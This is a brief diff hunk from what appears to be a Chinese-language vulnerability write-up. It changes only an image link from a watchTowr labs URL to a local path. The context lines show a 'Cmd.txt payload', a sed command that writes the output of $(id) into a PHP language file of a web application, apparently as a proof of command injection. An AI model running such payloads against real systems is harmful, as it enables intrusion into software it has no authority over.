@@ -18,4 +18,4 @@ Cmd.txt 有效载荷：
 sed -i s/Lock/"$(id)"/g /virus/dcweb/conf/lang/eng.utf8.lang.app.php
 ```
 
-![](https://labs.watchtowr.com/content/images/2023/10/image-13.png)
+![](images/Zd0S2image-13.png)
